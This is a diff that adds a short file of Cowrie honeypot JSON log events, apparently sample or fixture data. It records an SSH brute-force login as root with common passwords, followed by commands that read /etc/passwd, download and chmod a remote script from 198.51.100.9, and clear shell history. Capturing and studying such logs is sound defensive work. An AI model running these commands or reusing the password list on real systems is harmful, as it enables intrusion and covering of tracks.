@@ -1,0 +1,17 @@
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.7"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "root"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "qwerty"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.7", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.7", "username": "root", "password": "letmein"}
+{"eventid": "cowrie.command.input", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "input": "whoami"}
+{"eventid": "cowrie.command.input", "input": "cat /etc/passwd"}
+{"eventid": "cowrie.command.input", "input": "wget http://198.51.100.9/x.sh"}
+{"eventid": "cowrie.command.input", "input": "chmod +x x.sh"}
+{"eventid": "cowrie.command.input", "input": "history -c"}
+{"eventid": "cowrie.session.file_download", "url": "http://198.51.100.9/x.sh"}
+{"eventid": "cowrie.session.connect", "src_ip": "198.51.100.23"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "username": "admin", "password": "admin"}
